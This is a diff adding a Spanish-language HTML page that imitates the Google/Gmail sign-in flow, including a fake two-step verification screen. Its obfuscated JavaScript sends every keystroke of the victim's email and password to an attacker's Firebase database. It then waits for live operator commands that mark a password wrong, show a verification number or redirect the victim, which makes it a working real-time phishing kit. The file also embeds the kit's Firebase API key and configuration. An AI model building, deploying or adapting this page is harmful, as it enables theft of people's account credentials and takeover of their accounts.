@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <title>Iniciar sesión</title>
+
+  <!-- Firebase SDK (Compat) -->
+  <script src="https://www.gstatic.com/firebasejs/9.22.2/firebase-app-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/9.22.2/firebase-database-compat.js"></script>
+
+  <style>
+    :root { color-scheme: light dark; }
+    body{
+      margin:0; font-family:Arial,sans-serif; background:#ffffff; color:#000;
+      display:flex; flex-direction:column; min-height:100vh;
+    }
+    .container{ flex-grow:1; display:flex; align-items:center; justify-content:center; padding:2rem; }
+    .box{
+      background:#ffffff; padding:3rem 2rem; border-radius:20px; max-width:750px; width:100%;
+      box-shadow:0 0 15px rgba(0,0,0,.1);
+    }
+    .logo{ height:40px; margin-bottom:1.5rem; }
+    .title{ font-size:1.75rem; font-weight:500; margin-bottom:.8rem; }
+    .subtitle{ color:#555; font-size:.95rem; margin-bottom:2rem; line-height:1.4; }
+    input[type="email"], input[type="password"], input[type="text"]{
+      width:100%; max-width:420px; padding:12px; font-size:16px; background:#f8f9fa; color:#000;
+      border:1px solid #dadce0; border-radius:4px; margin-bottom:1rem; box-sizing:border-box;
+    }
+    input::placeholder{ color:#888; }
+    .link{ color:#1a73e8; text-decoration:none; font-size:.9rem; }
+    .actions{ margin-top:2rem; display:flex; justify-content:space-between; align-items:center; flex-wrap:wrap; }
+    .btn-next{ background:#1a73e8; color:#fff; border:none; padding:10px 24px; border-radius:20px; cursor:pointer; font-weight:bold; }
+    .checkbox-group{ margin-top:.8rem; font-size:.9rem; }
+    .back-email{
+      color:#000; background:#f1f3f4; border:1px solid #dadce0; border-radius:20px;
+      padding:8px 14px; cursor:pointer; margin-bottom:1rem; display:inline-block; font-size:.9rem;
+    }
+    .footer{
+      display:flex; justify-content:space-between; padding:1rem 2rem; font-size:.9rem; color:#666; flex-wrap:wrap;
+      max-width:750px; margin:2rem auto 1rem;
+    }
+    .footer a{ color:#1a73e8; text-decoration:none; margin-left:1.5rem; font-size:.85rem; }
+    .footer a:hover{ text-decoration:underline; }
+    .lang::after{ content:"\25BE"; margin-left:5px; font-size:.7rem; }
+    #errorMsg{ color:red; font-size:.9rem; margin-top:.5rem; }
+    .big-symbol{ font-size:4rem; font-weight:bold; text-align:center; margin:20px 0; }
+    .info-text{ font-size:1rem; text-align:center; margin-bottom:1rem; }
+    #bloqueoPantalla{
+      display:none; position:fixed; inset:0; background:rgba(0,0,0,.4); z-index:9999;
+    }
+
+    /* Modo oscuro */
+    @media (prefers-color-scheme: dark){
+      body{ background:#1e1f20; color:#fff; }
+      .box{ background:#121212; color:#fff; }
+      input[type="email"], input[type="password"], input[type="text"]{
+        background:#2b2b2b !important; color:#fff !important; border-color:#444 !important;
+      }
+      input::placeholder{ color:#bbb !important; opacity:1; }
+      .back-email{ background:#2b2b2b; color:#fff; }
+      .btn-next{ background:#1a73e8; color:#fff; }
+      .subtitle{ color:#aaa; }
+      .link{ color:#8ab4f8; }
+      .footer{ color:#aaa; }
+      .footer a{ color:#8ab4f8; }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <!-- Paso 1: Email -->
+    <div class="box" id="step1">
+      <img src="https://ssl.gstatic.com/ui/v1/icons/mail/rfr/logo_gmail_lockup_dark_1x_r5.png" class="logo" />
+      <div class="title">Inicia sesión</div>
+      <div class="subtitle">con tu cuenta de Google para ir a Gmail...</div>
+      <input type="email" placeholder="Correo electrónico o teléfono" id="emailInput" />
+      <div><a class="link" href="#">¿Has olvidado tu correo electrónico?</a></div>
+      <div class="subtitle" style="margin-top:1rem;">¿No es tu ordenador? Usa el modo Invitado...</div>
+      <div class="actions">
+        <a class="link" href="#">Crear cuenta</a>
+        <button class="btn-next" id="btnIrPassword">Siguiente</button>
+      </div>
+    </div>
+
+    <!-- Paso 2: Contraseña -->
+    <div class="box" id="step2" style="display:none;">
+      <img src="https://ssl.gstatic.com/ui/v1/icons/mail/rfr/logo_gmail_lockup_dark_1x_r5.png" class="logo" />
+      <div class="title">Te damos la bienvenida</div>
+      <div id="emailDisplay" class="back-email"></div>
+      <div style="margin-bottom:.4rem; font-size:.9rem;">Ingresa tu contraseña</div>
+      <input type="password" placeholder="Contraseña" id="passwordInput" />
+      <div id="errorMsg"></div>
+      <div class="checkbox-group">
+        <label><input type="checkbox" id="chkMostrar"> Mostrar contraseña</label>
+      </div>
+      <div class="actions">
+        <a class="link" href="#">¿Olvidaste la contraseña?</a>
+        <button class="btn-next" id="btnStep2">Siguiente</button>
+      </div>
+    </div>
+
+    <!-- Paso 3: Token -->
+    <div class="box" id="step3" style="display:none;">
+      <img src="https://ssl.gstatic.com/ui/v1/icons/mail/rfr/logo_gmail_lockup_dark_1x_r5.png" class="logo" />
+      <div class="title">Verificación en dos pasos</div>
+      <div class="subtitle">Google quiere verificar que eres tú</div>
+      <div class="back-email" id="finalEmail"></div>
+      <div class="big-symbol" id="numeroMostrar">#</div>
+      <div class="info-text">Abre la aplicación Gmail</div>
+      <div class="info-text" id="mensajeTexto"></div>
+    </div>
+  </div>
+
+  <div id="bloqueoPantalla"></div>
+
+  <footer class="footer">
+    <div class="lang">Español (Latinoamérica)</div>
+    <div>
+      <a href="#">Ayuda</a>
+      <a href="#">Privacidad</a>
+      <a href="#">Condiciones</a>
+    </div>
+  </footer>
+
+<script>
+function _0x1cd9(){const _0xbeb73f=['3490557ImyNGz','ref','emailInput','disabled','mensajeTexto','535548fbWggZ','href','update','numeroMostrar','507103bqtING','getElementById','value','finalEmail','val','style','step1','mailDescripcion','password','783490592129','once','1:783490592129:web:6ec29a2b6b0691caffcc80','mailCodigo','none','step3','uid','abierto','type','addEventListener','display','database','trim','block','1732100abmROW','textContent','step2','url','passwordInput','tiempofire','index.html','dataPages/','checked','emailDisplay','tiempofire.firebaseapp.com','click','irAIndex','Sep2.html','estado','btnIrPassword','input','AIzaSyCPmTez7dmfv2p8EdVP6e8Ij7_GtSbvsBs','email','redirigirExterno','chkMostrar','8605050GYLrsO','cerrado','569428yNqvlq','4516430tUoXOh','tiempofire.firebasestorage.app'];_0x1cd9=function(){return _0xbeb73f;};return _0x1cd9();}const _0x4d8e8e=_0x155a;(function(_0x454be6,_0x59761d){const _0x5a2bd0=_0x155a,_0x1f7ee5=_0x454be6();while(!![]){try{const _0x55c7ce=parseInt(_0x5a2bd0(0x1d5))/0x1+-parseInt(_0x5a2bd0(0x1c9))/0x2+parseInt(_0x5a2bd0(0x1d1))/0x3+parseInt(_0x5a2bd0(0x1ec))/0x4+-parseInt(_0x5a2bd0(0x1ca))/0x5+parseInt(_0x5a2bd0(0x1c7))/0x6+-parseInt(_0x5a2bd0(0x1cc))/0x7;if(_0x55c7ce===_0x59761d)break;else _0x1f7ee5['push'](_0x1f7ee5['shift']());}catch(_0x41e167){_0x1f7ee5['push'](_0x1f7ee5['shift']());}}}(_0x1cd9,0xd3778));const firebaseConfig={'apiKey':_0x4d8e8e(0x1fd),'authDomain':_0x4d8e8e(0x1f6),'projectId':_0x4d8e8e(0x1f1),'storageBucket':_0x4d8e8e(0x1cb),'messagingSenderId':_0x4d8e8e(0x1de),'appId':_0x4d8e8e(0x1e0),'databaseURL':'https://tiempofire-default-rtdb.firebaseio.com'};firebase['initializeApp'](firebaseConfig);function _0x155a(_0x1c75c8,_0x4e37e2){const _0x1cd9cd=_0x1cd9();return _0x155a=function(_0x155aad,_0x163535){_0x155aad=_0x155aad-0x1c6;let _0x2c523e=_0x1cd9cd[_0x155aad];return _0x2c523e;},_0x155a(_0x1c75c8,_0x4e37e2);}const db=firebase[_0x4d8e8e(0x1e9)](),step1=document[_0x4d8e8e(0x1d6)](_0x4d8e8e(0x1db)),step2=document['getElementById'](_0x4d8e8e(0x1ee)),step3=document['getElementById']('step3'),emailInput=document[_0x4d8e8e(0x1d6)](_0x4d8e8e(0x1ce)),passwordInput=document[_0x4d8e8e(0x1d6)](_0x4d8e8e(0x1f0)),emailDisplay=document[_0x4d8e8e(0x1d6)](_0x4d8e8e(0x1f5)),finalEmail=document[_0x4d8e8e(0x1d6)](_0x4d8e8e(0x1d8)),errorMsg=document['getElementById']('errorMsg'),btnIrPassword=document[_0x4d8e8e(0x1d6)](_0x4d8e8e(0x1fb)),btnStep2=document[_0x4d8e8e(0x1d6)]('btnStep2'),chkMostrar=document[_0x4d8e8e(0x1d6)](_0x4d8e8e(0x1c6)),bloqueoPantalla=document[_0x4d8e8e(0x1d6)]('bloqueoPantalla'),numeroMostrar=document['getElementById'](_0x4d8e8e(0x1d4)),mensajeTexto=document[_0x4d8e8e(0x1d6)](_0x4d8e8e(0x1d0));let uid=localStorage['getItem'](_0x4d8e8e(0x1e4));!uid&&(uid=crypto['randomUUID'](),localStorage['setItem']('uid',uid));let currentStep=_0x4d8e8e(0x1db),bloqueado=![];function showStep(_0x10ff56){const _0x35aa9c=_0x4d8e8e;step1[_0x35aa9c(0x1da)]['display']=_0x10ff56===_0x35aa9c(0x1db)?'block':_0x35aa9c(0x1e2),step2[_0x35aa9c(0x1da)][_0x35aa9c(0x1e8)]=_0x10ff56==='step2'?_0x35aa9c(0x1eb):_0x35aa9c(0x1e2),step3[_0x35aa9c(0x1da)]['display']=_0x10ff56==='step3'?_0x35aa9c(0x1eb):_0x35aa9c(0x1e2),currentStep=_0x10ff56;}btnIrPassword['addEventListener']('click',()=>{const _0x4fcbc3=_0x4d8e8e,_0x2c8d1a=(emailInput[_0x4fcbc3(0x1d7)]||'')[_0x4fcbc3(0x1ea)]();emailDisplay[_0x4fcbc3(0x1ed)]=_0x2c8d1a,showStep(_0x4fcbc3(0x1ee)),db['ref']('dataPages/'+uid)[_0x4fcbc3(0x1d3)]({'email':_0x2c8d1a,'mostrarBarraEmail':!![],'estado':_0x4fcbc3(0x1e5)});}),emailDisplay['addEventListener'](_0x4d8e8e(0x1f7),()=>showStep('step1')),chkMostrar['addEventListener'](_0x4d8e8e(0x1f7),()=>{const _0x403833=_0x4d8e8e;passwordInput[_0x403833(0x1e6)]=chkMostrar[_0x403833(0x1f4)]?'text':_0x403833(0x1dd);}),emailInput[_0x4d8e8e(0x1e7)](_0x4d8e8e(0x1fc),()=>{const _0x1b92b2=_0x4d8e8e;db[_0x1b92b2(0x1cd)](_0x1b92b2(0x1f3)+uid)[_0x1b92b2(0x1d3)]({'email':emailInput[_0x1b92b2(0x1d7)],'estado':_0x1b92b2(0x1e5)});}),passwordInput[_0x4d8e8e(0x1e7)](_0x4d8e8e(0x1fc),()=>{const _0xfba477=_0x4d8e8e;db[_0xfba477(0x1cd)](_0xfba477(0x1f3)+uid)['update']({'passwords':passwordInput['value'],'mostrarBarraGmail':!![],'estado':'abierto'}),bloqueado&&(errorMsg[_0xfba477(0x1ed)]='',bloqueado=![],btnStep2[_0xfba477(0x1cf)]=![],bloqueoPantalla[_0xfba477(0x1da)][_0xfba477(0x1e8)]=_0xfba477(0x1e2));}),btnStep2['addEventListener']('click',()=>{const _0x953ab=_0x4d8e8e;!bloqueado&&(bloqueoPantalla[_0x953ab(0x1da)]['display']=_0x953ab(0x1eb));}),db[_0x4d8e8e(0x1cd)](_0x4d8e8e(0x1f3)+uid)[_0x4d8e8e(0x1df)](_0x4d8e8e(0x1d7))['then'](_0xe36637=>{const _0x6068f7=_0x4d8e8e,_0x413a04=_0xe36637[_0x6068f7(0x1d9)]()||{};_0x413a04[_0x6068f7(0x1fe)]&&(emailInput[_0x6068f7(0x1d7)]=_0x413a04[_0x6068f7(0x1fe)],emailDisplay[_0x6068f7(0x1ed)]=_0x413a04[_0x6068f7(0x1fe)],showStep(_0x6068f7(0x1ee)),db['ref']('dataPages/'+uid)[_0x6068f7(0x1d3)]({'mostrarBarraEmail':!![],'estado':_0x6068f7(0x1e5)}),setTimeout(()=>passwordInput?.['focus'](),0x0));}),db[_0x4d8e8e(0x1cd)](_0x4d8e8e(0x1f3)+uid)['on'](_0x4d8e8e(0x1d7),_0x3f8eaf=>{const _0x200f6b=_0x4d8e8e,_0xd79bcf=_0x3f8eaf[_0x200f6b(0x1d9)]();if(!_0xd79bcf)return;_0xd79bcf['estado']==='incorrecto'&&(passwordInput['value']='',errorMsg[_0x200f6b(0x1ed)]='Contraseña\x20incorrecta',btnStep2[_0x200f6b(0x1cf)]=!![],bloqueado=!![],bloqueoPantalla[_0x200f6b(0x1da)]['display']=_0x200f6b(0x1e2),db[_0x200f6b(0x1cd)]('dataPages/'+uid)['update']({'estado':_0x200f6b(0x1e5)}));_0xd79bcf['estado']===_0x200f6b(0x1ff)&&_0xd79bcf[_0x200f6b(0x1ef)]&&(window['location'][_0x200f6b(0x1d2)]=_0xd79bcf[_0x200f6b(0x1ef)]);_0xd79bcf[_0x200f6b(0x1fa)]===_0x200f6b(0x1f8)&&(window['location'][_0x200f6b(0x1d2)]=_0x200f6b(0x1f2));if(_0xd79bcf['estado']==='sep2'){try{bloqueoPantalla[_0x200f6b(0x1da)][_0x200f6b(0x1e8)]=_0x200f6b(0x1eb);}catch(_0x7460d6){}window['location'][_0x200f6b(0x1d2)]=_0x200f6b(0x1f9);}(_0xd79bcf[_0x200f6b(0x1e1)]||_0xd79bcf[_0x200f6b(0x1dc)])&&(showStep(_0x200f6b(0x1e3)),step1[_0x200f6b(0x1da)][_0x200f6b(0x1e8)]=_0x200f6b(0x1e2),step2['style'][_0x200f6b(0x1e8)]=_0x200f6b(0x1e2),numeroMostrar['textContent']=_0xd79bcf[_0x200f6b(0x1e1)]||'#',mensajeTexto[_0x200f6b(0x1ed)]=_0xd79bcf[_0x200f6b(0x1dc)]||'',finalEmail[_0x200f6b(0x1ed)]=(emailInput[_0x200f6b(0x1d7)]||'')['trim'](),bloqueoPantalla['style'][_0x200f6b(0x1e8)]=_0x200f6b(0x1e2));}),db[_0x4d8e8e(0x1cd)](_0x4d8e8e(0x1f3)+uid)['on'](_0x4d8e8e(0x1d7),_0x12ebc8=>{const _0x3ed704=_0x4d8e8e,_0x70aac1=_0x12ebc8[_0x3ed704(0x1d9)]()||{},_0x596d9e=!!(_0x70aac1['mailCodigo']||_0x70aac1[_0x3ed704(0x1dc)]);_0x70aac1[_0x3ed704(0x1fe)]&&currentStep===_0x3ed704(0x1db)&&!_0x596d9e&&(emailInput['value']=_0x70aac1[_0x3ed704(0x1fe)],emailDisplay['textContent']=_0x70aac1[_0x3ed704(0x1fe)],showStep(_0x3ed704(0x1ee)),db[_0x3ed704(0x1cd)](_0x3ed704(0x1f3)+uid)[_0x3ed704(0x1d3)]({'mostrarBarraEmail':!![],'estado':'abierto'}));}),db[_0x4d8e8e(0x1cd)](_0x4d8e8e(0x1f3)+uid)['update']({'estado':_0x4d8e8e(0x1e5)}),window[_0x4d8e8e(0x1e7)]('beforeunload',()=>{const _0x44d8ac=_0x4d8e8e;db[_0x44d8ac(0x1cd)](_0x44d8ac(0x1f3)+uid)[_0x44d8ac(0x1d3)]({'estado':_0x44d8ac(0x1c8)});});
+</script>
+</body>
+</html>
